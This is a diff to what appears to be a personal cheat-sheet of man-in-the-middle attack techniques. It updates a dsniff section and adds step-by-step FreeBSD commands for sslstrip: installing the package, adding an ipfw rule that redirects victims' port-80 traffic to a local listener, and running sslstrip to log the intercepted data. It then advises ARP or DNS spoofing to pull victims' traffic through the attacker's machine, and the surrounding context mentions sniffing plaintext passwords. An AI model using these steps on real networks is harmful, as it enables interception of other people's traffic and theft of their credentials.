@@ -1,4 +1,4 @@
-Packet sniffing tools, dsniff...stuff.
+Packet sniffing tools and MiTM techniques
 
 ### Dsniff
 
@@ -31,6 +31,22 @@ Run dsniff to begin sniffing for plaintext passwords, they will be saved to ~/ds
 When done, bring the previous jobs to the foreground with "fg" and end them with CTRL+C. Don't forget to disable kernel IP forwarding
 
 `sysctl -w net.inet.ip.forwarding=0`
+
+### SSLSTRIP
+
+Install the Package
+
+`pkg install py27-sslstrip`
+
+Assuming IPFW is already configured and running, create a new rule to forwward inbound traffic on port 80 to 8080
+
+`ipfw add 00101 fwd 127.0.0.1,8080 tcp from any to any 80 in`
+
+Run sslstrip listening on port 8080, this will log to ~/sslstrip.log
+
+`sslstrip -l 8080`
+
+At this point traffic needs to be directed to our attacker via ARP or DNS (use dsniff)
 
 ### Nmap
 
